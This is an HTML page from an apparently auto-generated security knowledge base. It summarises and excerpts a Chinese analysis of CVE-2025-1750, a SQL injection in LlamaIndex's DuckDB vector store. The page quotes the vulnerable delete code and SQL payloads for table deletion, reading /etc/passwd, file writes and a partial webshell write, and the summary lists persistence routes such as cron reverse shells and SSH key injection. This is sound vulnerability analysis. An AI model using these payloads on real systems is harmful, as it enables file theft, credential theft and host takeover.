@@ -1,0 +1,300 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>全方位深入分析CVE-2025-1750——SQL注入可升级为任意文件读写/潜在RCE - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>全方位深入分析CVE-2025-1750——SQL注入可升级为任意文件读写/潜在RCE</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：全方位深入分析CVE-2025-1750——SQL 注入可升级到任意文件读写/潜在 RCE</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-18
+ · 作者：醉椛酌 · <a href="https://xz.aliyun.com/news/91282" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：持久化        </div>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+CVE-2025-1750 是 LLM 应用框架 LlamaIndex 中 llama-index-vector-stores-duckdb 组件（&lt; 0.3.1）的严重漏洞，CVSS 评分 9.8（Critical）。该组件是基于 DuckDB 实现的向量存储后端，广泛用于 RAG（检索增强生成）场景下的向量嵌入持久化与相似度检索。漏洞本质为经典 SQL 注入，但因 DuckDB 是进程内（In-Process）嵌入式 OLAP 数据库，内置大量文件系统操作能力，使注入点可升级为任意文件读写并最终实现远程代码执行（RCE），危害远超传统数据库层 SQL 注入。该漏洞属于 AI 应用基础设施/供应链安全范畴，攻击目标直指 LLM 应用部署环境。
+
+【时间线】
+- 受影响版本：llama-index-vector-stores-duckdb &lt; 0.3.1
+- 修复版本：0.3.1，修复方式为将 f-string 字符串拼接改为参数化查询（$1 占位符）
+- 文章发布于 2026-01-18，属于漏洞披露后的深度技术分析与本地复现文章
+
+【攻击原理】
+1. 注入根因：DuckDBVectorStore 类的 delete() 方法将用户可控的 ref_doc_id 参数通过 Python f-string 直接拼接进 DELETE 语句，未使用参数化查询，单引号包裹使攻击者可轻易逃逸 WHERE 子句（如 &#39; OR 1=1; -- 可删除全表）。
+2. 堆叠查询：DuckDB 支持分号分隔的多语句执行，攻击者可在一次注入中运行任意 SQL 命令。
+3. 危害放大器：DuckDB 为嵌入式分析型数据库，内置 read_text/read_csv/glob（任意文件读取与目录遍历）、COPY TO（任意文件写入且默认覆盖已有文件）、Python UDF、动态扩展加载（INSTALL/LOAD）等系统级函数，使数据库层注入直接转化为主机层攻击能力。
+
+【攻击详情】
+- 任意文件读取：通过 read_text(&#39;/etc/passwd&#39;)、glob(&#39;/*&#39;) 等读取系统敏感文件（/etc/shadow、SSH 私钥、bash_history 等）；针对 LLM 应用重点窃取 .env、OpenAI API 密钥、HuggingFace token、应用配置等 AI 凭据资产。
+- 任意文件写入：利用 COPY TO 写入 Webshell（PHP/Python）、覆盖 .bashrc、authorized_keys、项目 Python 模块、sitecustomize.py 等。
+- RCE 与持久化路径：
+  1. 向 Web 目录写入 Webshell 直接获得命令执行；
+  2. 写入 /etc/cron.d 定时任务（每分钟反弹 Shell）实现持久化；
+  3. 创建 systemd 服务（Restart=always）实现开机自启与自动重连的持久化；
+  4. 注入攻击者 SSH 公钥到 authorized_keys 实现免密持久访问；
+  5. 劫持 sitecustomize.py、requests 库等 Python 模块，在解释器启动或模块重载时触发恶意代码；
+  6. 利用 DuckDB Python UDF 或 INSTALL/LOAD 恶意 .duckdb_extension 扩展直接执行代码。
+- 数据外带：盲注场景下将敏感数据 COPY 到可访问文件，或结合 HTTP/DNS 外带。
+- 本地复现：文章提供逻辑复现脚本，绕过 llama-index 旧版依赖冲突，直接用 duckdb 原生库模拟漏洞 delete 方法并验证任意文件写入。
+
+【攻击特征】
+1. 攻击目标为 AI 应用基础设施（LLM 框架向量存储组件），被窃取资产具有明显 AI 特征（OpenAI/HuggingFace 凭据、.env 密钥），属于针对 AI 系统的攻击范畴。
+2. 攻击链完整覆盖 ATT&amp;CK 多战术阶段：初始访问（SQL 注入）→ 凭据窃取 → 持久化（计划任务 T1053.003、系统服务 T1543.002、账户操纵-SSH 密钥 T1098.004、事件触发执行 T1546）→ 命令执行与控制（反弹 Shell）。
+3. 持久化手段多样化：cron 定时任务、systemd 服务、shell 配置文件劫持、SSH 公钥注入、Python 包/模块劫持（sitecustomize.py、requests 库覆盖），系统覆盖 Linux 主机常见持久化攻击面，文章明确以&#39;实现持久化&#39;为目标展开多节详述。
+4. 攻击全程滥用 DuckDB 合法数据库功能（文件函数、COPY、UDF、扩展机制），无需落地独立恶意工具，具有&#39;滥用合法功能&#39;的隐蔽特征。
+5. 防御要点明确：参数化查询是防御 SQL 注入的黄金标准，简单转义因规则差异与二阶注入风险不可靠；同时应限制 DuckDB 进程的文件系统与网络访问权限，实现纵深防御。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:20:46</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>全方位深入分析CVE-2025-1750——SQL 注入可升级到任意文件读写/潜在 RCE</p>
+    <div class="analysis" style="white-space:pre-wrap;">LlamaIndex DuckDBVectorStore：SQL 注入可升级到任意文件读写潜在 RCE（CVE-2025-1750）
+漏洞概述
+CVE-2025-1750 是 LlamaIndex 项目中
+llama-index-vector-stores-duckdb
+组件存在的一个严重安全漏洞。该漏洞的根本原因是代码中存在经典的 SQL 注入缺陷，但由于底层数据库 DuckDB 的特性，使得这一注入点可以被利用升级为任意文件读写，进而实现远程代码执行。
+受影响组件: LlamaIndex (
+llama-index-vector-stores-duckdb
+&lt; 0.3.1)
+漏洞类型: SQL 注入 → 任意文件读写 → RCE
+CVSS 评分: 9.8 (Critical)
+受影响版本: &lt; 0.3.1
+为什么这个漏洞如此危险
+传统意义上，SQL 注入漏洞的危害通常局限于数据库层面：数据泄露、数据篡改、权限提升等。但 CVE-2025-1750 的特殊性在于目标数据库是 DuckDB。
+DuckDB 不同于 MySQL、PostgreSQL 这类典型的客户端-服务器架构数据库，它是一个嵌入式分析型数据库（In-Process OLAP Database）。为了支持高效的数据分析场景，DuckDB 内置了大量强大的文件系统操作函数，包括直接读写本地文件系统，读取 CSV、JSON、Parquet 等多种格式文件，执行 Python UDF（用户自定义函数），以及加载动态链接库扩展。
+这种设计在数据分析场景下非常实用，但在存在 SQL 注入漏洞时，这些特性就成为了攻击者的武器库。
+LlamaIndex 向量存储架构
+LlamaIndex 是一个流行的 LLM 应用框架，其中的向量存储组件负责持久化和检索文档的向量表示。
+llama-index-vector-stores-duckdb
+是基于 DuckDB 实现的向量存储后端，主要用于存储文档的向量嵌入，支持高效的相似度搜索，以及管理文档元数据和引用关系。
+在这个上下文中，
+ref_doc_id
+参数用于标识需要删除的文档引用 ID，这是一个典型的用户可控输入。
+漏洞原理
+该漏洞被评定为严重（Critical），因为它不仅允许攻击者操纵数据库查询，还可升级为任意文件读取、写入，并最终导致远程代码执行（RCE）。
+受影响组件: LlamaIndex (
+llama-index-vector-stores-duckdb
+)
+漏洞类型: SQL 注入 (SQL Injection)
+漏洞的核心在于
+DuckDBVectorStore
+类的
+delete
+方法中，对用户输入的
+ref_doc_id
+参数未进行充分的清洗或参数化处理，而是直接将其拼接到了 SQL 查询语句中。
+由于 DuckDB 是一个进程内（In-Process）的 SQL OLAP 数据库，它拥有非常强大的文件系统访问能力（旨在方便数据导入导出）。当 SQL 注入发生时，攻击者可以直接调用 DuckDB 的系统级函数。
+攻击者通过精心构造
+ref_doc_id
+，可以将攻击升级为 RCE。
+漏洞源码分析
+让我们直接看看漏洞代码。在
+llama-index-vector-stores-duckdb
+&lt; 0.3.1 版本中，
+duckdb_base.py
+文件的
+delete
+方法实现如下：
+def delete(self, ref_doc_id: str, **delete_kwargs: Any) -&gt; None:
+    self._connection.execute(
+        f&#34;DELETE FROM {self.table_name} WHERE ref_doc_id = &#39;{ref_doc_id}&#39;&#34;
+    )
+这是一个典型的 SQL 注入漏洞点。问题所在很明确：用户输入
+ref_doc_id
+未经过滤，使用 f-string 直接拼接 SQL 语句，没有使用参数化查询，单引号包裹使得攻击者可以轻松逃逸 WHERE 子句。
+当攻击者传入
+&#39; OR 1=1; --
+作为
+ref_doc_id
+时，实际执行的 SQL 变为：
+DELETE FROM vector_data WHERE ref_doc_id = &#39;&#39; OR 1=1; --&#39;
+这会删除表中的所有记录。
+但这只是最基础的攻击。真正的问题在于，DuckDB 支持堆叠查询（Stacked Queries），即用分号分隔多条 SQL 语句。攻击者可以在同一次执行中运行任意 SQL 命令。
+SQL 注入到文件读写的攻击链
+语法逃逸与堆叠查询
+由于 SQL 解释器无法区分开发者的指令和用户的数据，攻击者可以通过构造特殊的字符来改变 SQL 语句的语法结构。
+最简单的逃逸 payload：
+&#39; UNION SELECT 1,2,3; --
+这会关闭原本的单引号，并注入额外的查询语句。但更危险的是堆叠查询：
+&#39;; DROP TABLE vector_data; --
+分号让第一条语句正常结束（即使 WHERE 条件为空），然后执行第二条恶意语句。
+DuckDB 文件系统函数利用
+DuckDB 提供了直接访问文件系统的函数，这在本应是数据隔离层的数据库中是非常少见的。
+文件读取
+DuckDB 的
+read_csv
+函数可以读取任意文件：
+SELECT * FROM read_csv(&#39;/etc/passwd&#39;);
+更危险的
+read_text
+函数可以读取任意文本内容：
+&#39;; SELECT * FROM read_text(&#39;/etc/passwd&#39;); --
+在 Python 代码中注入这个 payload：
+ref_doc_id = &#34;&#39;; SELECT * FROM read_text(&#39;/etc/passwd&#39;); --&#34;
+实际执行的 SQL：
+DELETE FROM vector_data WHERE ref_doc_id = &#39;&#39;; SELECT * FROM read_text(&#39;/etc/passwd&#39;); --&#39;
+文件写入
+DuckDB 的
+COPY
+命令可以将查询结果导出到文件：
+COPY (SELECT &#39;malicious content&#39;) TO &#39;/tmp/pwned.txt&#39;;
+通过 SQL 注入实现：
+ref_doc_id = &#34;&#39;; COPY (SELECT &#39;SYSTEM_PWNED&#39;) TO &#39;/tmp/pwned.txt&#39;; --&#34;
+目录遍历
+结合
+glob
+函数可以探测文件系统：
+&#39;; SELECT * FROM glob(&#39;/*&#39;); --
+这能列出根目录下的所有文件和目录。
+从文件写入到 RCE
+文件写入能力是 RCE 的关键跳板。攻击者可以根据目标环境选择不同的攻击向量。
+写入 Webshell
+如果目标是一个 Web 应用（如使用 LlamaIndex 的 Flask/FastAPI 服务），攻击者可以写入 Webshell：
+ref_doc_id = &#34;&#34;&#34;&#39;; COPY (SELECT &#39;&lt;?php system($_GET[&#34;cmd&#34;]); ?&gt;&#39;) TO 
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
